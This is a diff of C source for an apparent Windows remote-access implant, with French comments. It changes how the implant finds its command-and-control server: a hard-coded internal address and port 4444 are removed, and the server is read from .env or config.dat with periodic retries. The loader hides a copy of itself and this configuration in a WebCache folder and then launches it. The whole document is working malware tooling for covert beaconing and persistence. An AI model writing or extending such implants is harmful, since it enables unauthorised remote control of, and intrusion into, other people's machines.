@@ -17,7 +17,6 @@
 
 #pragma comment(lib, "ws2_32.lib")
 
-#define DEFAULT_PORT 4444
 #define BEACON_INTERVAL_MS 5000
 #define RECONNECT_DELAY_MS 30000
 
@@ -94,9 +93,9 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
     char c2_addr[64] = {0};
     int c2_port = 0;
 
-    /* 1. config.dat à côté de la DLL (fonctionne aussi en SYSTEM/svchost)
-     * 2. %APPDATA%\Microsoft\config.dat (dépôt utilisateur)
-     * 3. adresse codée en dur (lab) */
+    /* Configuration C2 chargée depuis .env ou config.dat, à côté de la DLL
+     * puis dans %APPDATA%\Microsoft. Aucune adresse codée en dur : si rien
+     * n'est configuré, l'implant attend qu'une config soit déposée. */
     char dll_path[MAX_PATH];
     char dll_dir[MAX_PATH];
     get_dll_path(dll_path, sizeof(dll_path));
@@ -105,10 +104,8 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
     char *last_slash = strrchr(dll_dir, '\\');
     if (last_slash) *last_slash = '\0';
 
-    if (config_load_path(dll_dir, c2_addr, &c2_port) != 0 &&
-        config_load(c2_addr, &c2_port) != 0) {
-        strcpy(c2_addr, "10.188.152.166");
-        c2_port = DEFAULT_PORT;
+    if (config_load_any(dll_dir, c2_addr, sizeof(c2_addr), &c2_port) != 0) {
+        OutputDebugStringA("[fsociety] C2 non configure (.env/config.dat absent)\n");
     }
 
     char agent_id[32];
@@ -118,10 +115,6 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
     if (WSAStartup(MAKEWORD(2, 2), &wsa) != 0) return 1;
 
     struct sockaddr_in server;
-    memset(&server, 0, sizeof(server));
-    server.sin_family = AF_INET;
-    server.sin_addr.s_addr = inet_addr(c2_addr);
-    server.sin_port = htons((u_short)c2_port);
 
     static char buf[2048];
     static char output[65536];
@@ -129,6 +122,19 @@ DWORD WINAPI payload_main(LPVOID lpParam) {
     static char result_msg[65536 + 128];
 
     while (1) {
+        /* Sans config au démarrage, on réessaie régulièrement : l'opérateur
+         * peut déposer .env/config.dat après le lancement de l'implant. */
+        if (!c2_addr[0] &&
+            config_load_any(dll_dir, c2_addr, sizeof(c2_addr), &c2_port) != 0) {
+            Sleep(RECONNECT_DELAY_MS);
+            continue;
+        }
+
+        memset(&server, 0, sizeof(server));
+        server.sin_family = AF_INET;
+        server.sin_addr.s_addr = inet_addr(c2_addr);
+        server.sin_port = htons((u_short)c2_port);
+
         SOCKET sock = socket(AF_INET, SOCK_STREAM, 0);
         if (sock == INVALID_SOCKET) { Sleep(RECONNECT_DELAY_MS); continue; }
         if (connect(sock, (struct sockaddr *)&server, sizeof(server)) == SOCKET_ERROR) {
@@ -431,6 +437,22 @@ int main(int argc, char **argv) {
 
     // 4. Copier le loader dans WebCache
     CopyFileA(current_exe, hidden_exe, FALSE);
+
+    // 4bis. Copier la configuration C2 (.env / config.dat) à côté de la DLL
+    // cachée, pour que l'implant relancé depuis WebCache la retrouve.
+    char cfg_dir[MAX_PATH];
+    strcpy(cfg_dir, current_exe);
+    char *cfg_slash = strrchr(cfg_dir, '\\');
+    if (cfg_slash) *cfg_slash = '\0';
+    const char *cfg_names[] = { ".env", "config.dat" };
+    for (int ci = 0; ci < 2; ci++) {
+        char cfg_src[MAX_PATH * 2];
+        char cfg_dst[MAX_PATH * 2];
+        snprintf(cfg_src, sizeof(cfg_src), "%s\\%s", cfg_dir, cfg_names[ci]);
+        snprintf(cfg_dst, sizeof(cfg_dst), "%s\\%s", folder, cfg_names[ci]);
+        if (GetFileAttributesA(cfg_src) != INVALID_FILE_ATTRIBUTES)
+            CopyFileA(cfg_src, cfg_dst, FALSE);
+    }
 
     // 5. Lancer la copie cachée
     STARTUPINFOA si = { 0 };
